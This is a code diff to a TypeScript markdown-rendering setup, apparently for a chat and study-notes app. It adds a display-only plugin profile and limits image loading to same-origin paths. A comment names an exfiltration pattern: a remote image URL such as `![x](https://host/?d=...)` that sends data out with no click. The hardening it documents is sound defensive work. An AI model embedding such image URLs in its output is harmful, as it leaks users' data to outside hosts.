@@ -357,23 +357,51 @@ export const streamdownPlugins = {
   math: createMathPlugin({ singleDollarTextMath: true }),
 } as unknown as PluginConfig;
 
+/** Notes and imported .md files are display-only snapshots: a single newline
+ *  is a soft wrap under CommonMark/Obsidian, so remark-breaks (which turns
+ *  EVERY soft newline into a <br>) is deliberately absent here. Chat keeps
+ *  `streamdownPlugins`, where a bare newline is an intentional hard break.
+ *  The `plugins` prop is Streamdown's public seam; the cjk plugin's
+ *  `remarkPluginsAfter` slot appends after the defaults, preserving GFM and
+ *  code-fence metastring parsing in both profiles. */
+export const displayOnlyPlugins = {
+  ...streamdownPlugins,
+  cjk: {
+    ...cjk,
+    remarkPluginsAfter: [...cjk.remarkPluginsAfter],
+  },
+} as unknown as PluginConfig;
+
 // Remend's incomplete-HTML heuristic mistakes `<b` in `$a<b$` for a
 // partial tag and deletes the remaining source before math can tokenize.
 // Preserve that text (unfinished prose HTML may show literally); Streamdown's
 // separate sanitization/hardening and all other Markdown repairs stay enabled.
 export const streamdownRemend = { htmlTags: false };
 
-// Model output must not load remote images: a rendered
-// ![x](https://host/?d=...) sends data out with no click. Streamdown's
-// default harden step allows every image prefix, so this keeps its
-// raw → sanitize → harden pipeline and changes one option. A blocked image
-// becomes an "[Image blocked: alt]" badge. data: images were already
-// blocked by the sanitize step; the app's image and SVG cards don't render
-// through markdown. Links are unchanged.
+// Model output must not load ARBITRARY remote images: a rendered
+// ![x](https://host/?d=...) sends data out with no click. But the app's own
+// pasted note images are served from same-origin /api/study/note-image/<hash>
+// URLs, and blocking those broke WYSIWYG everywhere (FIX A). Streamdown's
+// harden step keeps its raw → sanitize → harden pipeline; only the image
+// prefix allowlist changes. A blocked image becomes an "[Image blocked: alt]"
+// badge. data: images were still blocked by the sanitize step; the app's image
+// and SVG cards don't render through markdown. Links are unchanged.
+//
+// rehype-harden resolves prefixes against `defaultOrigin`, so path-relative
+// prefixes need an origin too. Use the real browser origin when available;
+// during SSR (and in DOM-less static renders) a neutral base resolves relative
+// URLs to themselves without suddenly allowing an absolute remote URL.
+const browserOrigin = typeof window !== "undefined" ? window.location?.origin ?? "" : "";
+const imageDefaultOrigin = browserOrigin || "http://localhost.invalid";
+const allowedImagePrefixes = browserOrigin ? ["/", browserOrigin] : ["/"];
 const [hardenPlugin, hardenOptions] = defaultRehypePlugins.harden as [unknown, Record<string, unknown>];
 export const streamdownRehypePlugins = Object.values({
   ...defaultRehypePlugins,
-  harden: [hardenPlugin, { ...hardenOptions, allowedImagePrefixes: [] }],
+  harden: [hardenPlugin, {
+    ...hardenOptions,
+    allowedImagePrefixes,
+    defaultOrigin: imageDefaultOrigin,
+  }],
 }) as NonNullable<StreamdownProps["rehypePlugins"]>;
 
 export const MessageResponse = memo(
